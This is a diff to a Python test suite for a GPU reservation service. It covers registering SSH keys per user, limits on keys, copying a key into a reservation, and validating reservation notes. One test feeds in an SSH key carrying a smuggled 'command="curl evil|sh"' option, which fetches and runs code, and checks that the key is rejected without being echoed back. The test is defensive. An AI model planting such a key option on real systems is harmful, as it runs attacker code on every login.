@@ -1,5 +1,6 @@
 """Resident GPU reservation mode: lanes, SSH grants through Nova metadata, and the in-VM agent."""
 
+import base64
 import json
 import re
 from contextlib import asynccontextmanager
@@ -15,13 +16,15 @@ from fastapi import HTTPException
 from pydantic import ValidationError
 from sqlalchemy.ext.asyncio import async_sessionmaker, create_async_engine
 
-from app.models.db import GpuReservation, GpuReservationDomainSettings, GpuResidentInstance
+from app.models.db import GpuReservation, GpuReservationDomainSettings, GpuResidentInstance, GpuUserSshKey
 from app.models.gpu_reservations import (
+    AddGpuSshKeyRequest,
     CreateResidentReservationRequest,
     GpuReservationMode,
+    UpdateResidentReservationRequest,
     normalize_ssh_public_key,
 )
-from app.services import gpu_access, gpu_resident
+from app.services import gpu_access, gpu_keys, gpu_resident
 from app.services import gpu_reservations as base
 from app.services.cloudinit import compose_userdata
 
@@ -47,7 +50,7 @@ def _naive(value: datetime) -> datetime:
 async def store(tmp_path, monkeypatch):
     engine = create_async_engine(f"sqlite+aiosqlite:///{tmp_path / 'gpu.sqlite'}")
     async with engine.begin() as conn:
-        for model in (GpuReservation, GpuResidentInstance, GpuReservationDomainSettings):
+        for model in (GpuReservation, GpuResidentInstance, GpuReservationDomainSettings, GpuUserSshKey):
             await conn.run_sync(model.__table__.create)
     factory = async_sessionmaker(engine, expire_on_commit=False)
     monkeypatch.setattr(base, "get_session_factory", lambda: factory)
@@ -90,6 +93,25 @@ async def _seed_resident(factory, *, name="lane-a", status="ready", instance_id=
         session.add(resident)
         await session.commit()
     return resident
+
+
+async def test_resident_settings_only_expose_instance_specs_to_managers(store):
+    old = await _seed_resident(store, name="previous")
+    current = await _seed_resident(store, name="current")
+    spec = {"image_id": "image-1", "network_id": "network-1", "boot_volume_size_gb": 256}
+    async with store() as session:
+        row = await session.get(GpuResidentInstance, current.resident_id)
+        row.instance_request = {**row.instance_request, **spec}
+        await session.commit()
+
+    settings = await gpu_resident.get_settings({**TOKEN, "is_domain_manager": True})
+    managed = {row["resident_id"]: row for row in settings["resident_instances"]}
+    assert {key: managed[current.resident_id][key] for key in spec} == spec
+    assert {key: managed[old.resident_id][key] for key in spec} == dict.fromkeys(spec)
+
+    settings = await gpu_resident.get_settings({**TOKEN, "is_domain_manager": False})
+    assert {row["resident_id"] for row in settings["resident_instances"]} == {old.resident_id, current.resident_id}
+    assert all(spec.keys().isdisjoint(row) for row in settings["resident_instances"])
 
 
 def _request(resident_id, *, start, hours=2, key=ED25519):
@@ -530,6 +552,7 @@ def test_ssh_command_is_visible_only_to_the_reservation_owner():
         revision="b" * 32,
         access_user="alice",
         floating_ip="203.0.113.7",
+        note=None,
     )
     owner = base._dto(row, project_id=PROJECT, user_id=USER, now=now)
     assert owner["access"] == {"user": "alice", "host": "203.0.113.7", "command": "ssh alice@203.0.113.7"}
@@ -619,3 +642,176 @@ async def test_resident_reservation_endpoint_rejects_ambiguous_keys_without_echo
     assert ED25519 not in response.text
     assert response.headers["cache-control"] == "no-store"
     create.assert_not_awaited()
+
+
+def _distinct_key(index: int) -> str:
+    return "ssh-ed25519 " + base64.b64encode(bytes([index + 1]) * 40).decode()
+
+
+async def test_registered_keys_are_deduplicated_limited_and_private_to_their_owner(store):
+    first = await gpu_keys.add_key(
+        TOKEN, AddGpuSshKeyRequest.model_validate({"public_key": _distinct_key(0) + " laptop"})
+    )
+    assert first["comment"] == "laptop" and first["fingerprint"].startswith("SHA256:")
+    again = await gpu_keys.add_key(TOKEN, AddGpuSshKeyRequest.model_validate({"public_key": _distinct_key(0)}))
+    assert again["key_id"] == first["key_id"]
+    assert [key["key_id"] for key in (await gpu_keys.list_keys(TOKEN))["keys"]] == [first["key_id"]]
+    assert "public_key" not in first  # the listing never needs to echo the key itself
+
+    stranger = {**TOKEN, "user_id": "user-2"}
+    assert (await gpu_keys.list_keys(stranger))["keys"] == []
+    with pytest.raises(HTTPException) as foreign_delete:
+        await gpu_keys.delete_key(stranger, first["key_id"])
+    assert foreign_delete.value.status_code == 404
+
+    for index in range(1, 20):
+        await gpu_keys.add_key(TOKEN, AddGpuSshKeyRequest.model_validate({"public_key": _distinct_key(index)}))
+    with pytest.raises(HTTPException) as full:
+        await gpu_keys.add_key(TOKEN, AddGpuSshKeyRequest.model_validate({"public_key": _distinct_key(30)}))
+    assert full.value.detail == "gpu_ssh_key_limit_reached"
+    await gpu_keys.delete_key(TOKEN, first["key_id"])
+    assert len((await gpu_keys.list_keys(TOKEN))["keys"]) == 19
+
+
+async def test_a_reservation_copies_the_registered_key_and_never_uses_another_users(store):
+    await _seed_mode(store)
+    lane = await _seed_resident(store)
+    mine = await gpu_keys.add_key(TOKEN, AddGpuSshKeyRequest.model_validate({"public_key": RSA}))
+    start = datetime.now(UTC).replace(microsecond=0) + timedelta(hours=1)
+    body = {
+        "resident_id": lane.resident_id,
+        "starts_at": start.isoformat(),
+        "ends_at": (start + timedelta(hours=1)).isoformat(),
+    }
+    created = await gpu_resident.create_resident_reservation(
+        object(), TOKEN, CreateResidentReservationRequest.model_validate({**body, "key_id": mine["key_id"]})
+    )
+    async with store() as session:
+        assert (await session.get(GpuReservation, created["reservation_id"])).ssh_public_key == RSA
+
+    await gpu_keys.delete_key(TOKEN, mine["key_id"])
+    async with store() as session:  # the copy outlives the registry entry
+        assert (await session.get(GpuReservation, created["reservation_id"])).ssh_public_key == RSA
+
+    with pytest.raises(HTTPException) as gone:
+        await gpu_resident.create_resident_reservation(
+            object(),
+            TOKEN,
+            CreateResidentReservationRequest.model_validate(
+                {
+                    **body,
+                    "starts_at": (start + timedelta(hours=5)).isoformat(),
+                    "ends_at": (start + timedelta(hours=6)).isoformat(),
+                    "key_id": mine["key_id"],
+                }
+            ),
+        )
+    assert gone.value.detail == "gpu_reservation_key_unavailable"
+    theirs = await gpu_keys.add_key(
+        {**TOKEN, "user_id": "user-2"}, AddGpuSshKeyRequest.model_validate({"public_key": _distinct_key(0)})
+    )
+    with pytest.raises(HTTPException) as foreign:
+        await gpu_resident.create_resident_reservation(
+            object(),
+            TOKEN,
+            CreateResidentReservationRequest.model_validate(
+                {
+                    **body,
+                    "starts_at": (start + timedelta(hours=8)).isoformat(),
+                    "ends_at": (start + timedelta(hours=9)).isoformat(),
+                    "key_id": theirs["key_id"],
+                }
+            ),
+        )
+    assert foreign.value.detail == "gpu_reservation_key_unavailable"
+
+
+def test_registered_key_ids_must_be_the_only_key_source_and_well_formed():
+    start = datetime(2030, 1, 1, tzinfo=UTC)
+    body = {
+        "resident_id": str(uuid4()),
+        "starts_at": start.isoformat(),
+        "ends_at": (start + timedelta(hours=1)).isoformat(),
+    }
+    CreateResidentReservationRequest.model_validate({**body, "key_id": "a" * 64})
+    for extra in ({"key_id": "a" * 64, "key_name": "k"}, {"key_id": "not-a-hash"}, {"key_id": "A" * 64}):
+        with pytest.raises(ValidationError):
+            CreateResidentReservationRequest.model_validate({**body, **extra})
+
+
+async def test_key_endpoints_are_private_to_the_caller_and_never_echo_a_rejected_key(monkeypatch):
+    add = AsyncMock(return_value={"key_id": "a" * 64})
+    delete = AsyncMock(return_value={"key_id": "a" * 64})
+    monkeypatch.setattr(gpu_keys, "add_key", add)
+    monkeypatch.setattr(gpu_keys, "delete_key", delete)
+    app = _api(monkeypatch, manager=False)  # keys are personal: no manager authority is involved
+
+    created = await _call(
+        app, "POST", "/api/v1/gpu-reservations/keys", json={"public_key": _distinct_key(0) + " me@host"}
+    )
+    assert created.status_code == 201 and created.headers["cache-control"] == "no-store"
+    assert add.await_args.args[1].comment == "me@host"
+
+    hostile = 'command="curl evil|sh" ' + ED25519
+    rejected = await _call(app, "POST", "/api/v1/gpu-reservations/keys", json={"public_key": hostile})
+    assert rejected.status_code == 422 and "curl evil" not in rejected.text
+    assert (await _call(app, "DELETE", "/api/v1/gpu-reservations/keys/not-a-hash")).status_code == 422
+    assert (await _call(app, "DELETE", f"/api/v1/gpu-reservations/keys/{'a' * 64}")).status_code == 200
+    delete.assert_awaited_once()
+
+
+async def test_a_reservation_note_is_trimmed_shown_to_everyone_and_replaced_on_edit(store):
+    await _seed_mode(store)
+    lane = await _seed_resident(store)
+    start = datetime.now(UTC).replace(microsecond=0) + timedelta(hours=1)
+    body = {
+        "resident_id": lane.resident_id,
+        "starts_at": start.isoformat(),
+        "ends_at": (start + timedelta(hours=1)).isoformat(),
+        "ssh_public_key": RSA,
+    }
+    created = await gpu_resident.create_resident_reservation(
+        object(), TOKEN, CreateResidentReservationRequest.model_validate({**body, "note": "  LLM 파인튜닝  "})
+    )
+    assert created["note"] == "LLM 파인튜닝"
+    other_project = {**TOKEN, "project_id": "project-2", "user_id": "user-2"}
+    rows = (
+        await base.list_reservations(
+            object(), other_project, starts_at=start - timedelta(hours=1), ends_at=start + timedelta(hours=3)
+        )
+    )["items"]
+    assert [row["note"] for row in rows] == ["LLM 파인튜닝"]
+    assert created["booked_by"].startswith("alice") and rows[0]["booked_by"] == created["booked_by"]
+    assert (
+        rows[0]["access"] is None and rows[0]["revision"] is None
+    )  # identity label only; key, IP and command stay private
+
+    edited = await gpu_resident.update_resident_reservation(
+        object(),
+        TOKEN,
+        created["reservation_id"],
+        UpdateResidentReservationRequest.model_validate(
+            {
+                "revision": created["revision"],
+                "starts_at": body["starts_at"],
+                "ends_at": body["ends_at"],
+                "ssh_public_key": RSA,
+                "note": "   ",
+            }
+        ),
+    )
+    assert edited["note"] is None
+
+
+def test_a_reservation_note_is_bounded_and_single_line():
+    start = datetime(2030, 1, 1, tzinfo=UTC)
+    body = {
+        "resident_id": str(uuid4()),
+        "starts_at": start.isoformat(),
+        "ends_at": (start + timedelta(hours=1)).isoformat(),
+        "ssh_public_key": RSA,
+    }
+    assert CreateResidentReservationRequest.model_validate({**body, "note": "x" * 120}).note == "x" * 120
+    for note in ("x" * 121, "line\nbreak"):
+        with pytest.raises(ValidationError):
+            CreateResidentReservationRequest.model_validate({**body, "note": note})
